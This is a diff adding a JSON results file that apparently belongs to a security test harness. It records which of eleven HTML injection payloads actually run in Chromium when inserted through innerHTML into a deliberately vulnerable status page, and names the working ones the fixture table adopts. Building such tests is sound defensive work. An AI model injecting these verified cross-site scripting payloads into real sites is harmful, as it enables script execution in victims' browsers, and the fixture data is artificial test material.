@@ -1,0 +1,63 @@
+{
+  "measured_at": "2026-12-18T01:12:00Z",
+  "how": "Chromium (the browser bin/pi uses for Playwright), about:blank, and for each candidate the test sets document.title='untitled' then document.body.innerHTML = candidate then waits 350 ms and reads document.title back. That is exactly what status.html on the vulnerable arm does with a status value (`cell.innerHTML = value`), so it measures which query-string payloads actually run once they have been injected as HTML, and which only appear as markup. The JS is in this file's `js` field so the run can be repeated.",
+  "js": "document.title='untitled'; document.body.innerHTML = CANDIDATE; await sleep(350); return document.title",
+  "results": {
+    "<svg/onload=document.title=1>": {
+      "dom": "<svg onload=\"document.title=1\"></svg>",
+      "executed": false,
+      "note": "the element is inserted and the attribute is there, but Chromium does not fire onload for an SVG element created by parsing a fragment - the shape everybody writes in a report and the one that does not run"
+    },
+    "<img src=x onerror=document.title=1>": {
+      "dom": "<img src=\"x\" onerror=\"document.title=1\">",
+      "executed": true,
+      "note": "executes, but only with a raw space, and a raw space is not a valid request target (tests/unit/test_signatures.py rejects a fixture containing one) - this is why the first version of the fixture table failed three rows"
+    },
+    "<img/src=x/onerror=document.title=1>": {
+      "dom": "<img src=\"x/onerror=document.title=1\">",
+      "executed": false,
+      "note": "the slash form parses the whole rest as the src value, so there is no onerror attribute at all - the shape the lane shipped first, measured on the live arm's DOM before it was replaced"
+    },
+    "<img\\tsrc=x\\tonerror=document.title=1>": {
+      "dom": "<img src=\"x\" onerror=\"document.title=1\">",
+      "executed": true,
+      "note": "a literal tab is HTML whitespace and parses correctly, but a tab is not a valid request target either"
+    },
+    "<details/open/ontoggle=document.title=1>": {
+      "dom": "<details open=\"\" ontoggle=\"document.title=1\"></details>",
+      "executed": true,
+      "note": "executes, needs no space, single tag: this is the payload the fixture table now uses"
+    },
+    "<video><source/onerror=document.title=1>": {
+      "dom": "<video><source onerror=\"document.title=1\"></video>",
+      "executed": true,
+      "note": "executes, needs no space: the second executing payload in the table"
+    },
+    "<audio><source/onerror=document.title=1>": {
+      "dom": "<audio><source onerror=\"document.title=1\"></audio>",
+      "executed": true,
+      "note": "same class as video"
+    },
+    "<svg><animate/onbegin=document.title=1>": {
+      "dom": "<svg><animate onbegin=\"document.title=1\"></animate></svg>",
+      "executed": true,
+      "note": "executes; kept out of the table because it needs two tags like the video form"
+    },
+    "<marquee/onstart=document.title=1>": {
+      "dom": "<marquee onstart=\"document.title=1\"></marquee>",
+      "executed": false,
+      "note": "no start event for a parsed marquee"
+    },
+    "<iframe/srcdoc=\"&lt;script&gt;parent.document.title=1&lt;/script&gt;\">": {
+      "dom": "<iframe srcdoc=\"&lt;script&gt;parent.document.title=1&lt;/script&gt;\">",
+      "executed": true,
+      "note": "executes, but the value has to keep its quotes, which a URL cannot carry unescaped"
+    },
+    "<script>alert(1)</script>": {
+      "dom": "unchanged",
+      "executed": false,
+      "note": "a script element assigned through innerHTML is inserted and never run - the reason the entry states this instead of claiming a working alert()"
+    }
+  },
+  "used_by": "gen_store_entry.PAYLOADS: `details` and `video` are the executing payloads, `script` is kept as the declared non-executing shape."
+}
